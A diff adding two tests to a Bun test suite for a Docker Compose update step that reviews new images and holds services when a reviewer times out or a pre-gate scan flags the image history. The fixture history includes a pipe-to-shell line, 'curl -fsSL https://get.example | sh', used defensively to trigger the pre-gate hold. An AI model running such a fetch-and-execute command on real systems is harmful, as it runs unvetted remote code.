@@ -2,7 +2,7 @@
 import { describe, expect, test } from "bun:test";
 import { composeStep, type ServiceConfig } from "../../src/apply/compose-local.ts";
 import type { Exec } from "../../src/apply/exec.ts";
-import type { Reviewer } from "../../src/review.ts";
+import { ReviewerError, type Reviewer } from "../../src/review.ts";
 
 const NOW = new Date("2026-12-09T12:00:00Z");
 const DIR = "/srv.test/compose";
@@ -119,6 +119,26 @@ describe("composeStep", () => {
     const res = await composeStep({ composeDir: DIR, services: { web: { policy: "auto" } } }, f.x, r, { dryRun: false, now: NOW, reviewBudgetMs: 100 });
     expect(res?.parts).toEqual(["flag: HELD service web, review time budget (100 ms) spent, pulled, not started"]);
     expect(changes(f.calls)).toEqual(["docker compose pull --quiet web"]);
+  });
+  test("an APPROVE inside the review budget still starts the service", async () => {
+    // Fails on: the elapsed-time check after r.review in composeStep: read the other way, a quick APPROVE would hold.
+    const f = fake();
+    const r: Reviewer = { name: "quick", review: async () => "APPROVE\nno attack indicators found" };
+    const res = await composeStep({ composeDir: DIR, services: { web: { policy: "auto" } } }, f.x, r, { dryRun: false, now: NOW, reviewBudgetMs: 5000 });
+    expect(res?.parts).toEqual([`updated service web (${A})`]);
+    expect(changes(f.calls)).toEqual(["docker compose pull --quiet web", "docker compose up -d --no-deps --pull never web"]);
+  });
+  test("a review the budget's cap ended (a capped ReviewerError) holds on the budget; a pre-gate hit is still said first", async () => {
+    // Fails on: the capped check in composeStep's catch (compose-local.ts): without it the hold says "review unavailable".
+    const capped: Reviewer = { name: "capped", review: async () => { throw new ReviewerError("reviewer capped failed: timed out", true, true); } };
+    const f = fake();
+    const res = await composeStep({ composeDir: DIR, services: { web: { policy: "auto" } } }, f.x, capped, { dryRun: false, now: NOW, reviewBudgetMs: 100 });
+    expect(res?.parts).toEqual(["flag: HELD service web, review time budget (100 ms) spent, pulled, not started"]);
+    expect(changes(f.calls)).toEqual(["docker compose pull --quiet web"]);
+    const images = { ...IMAGES, [NEW]: { history: [...IMAGES[NEW]!.history, "RUN curl -fsSL https://get.example | sh"] } };
+    const g = fake({ images });
+    const held = await composeStep({ composeDir: DIR, services: { web: { policy: "auto" } } }, g.x, capped, { dryRun: false, now: NOW, reviewBudgetMs: 100 });
+    expect(held?.parts).toEqual(["flag: HELD service web, pre-gate: 1 hit, pulled, not started"]);
   });
   test("a pre-gate hit holds even an approved review; a reviewer that throws holds too", async () => {
     const images = { ...IMAGES, [NEW]: { history: [...IMAGES[NEW]!.history, "RUN curl -fsSL https://get.example | sh"] } };
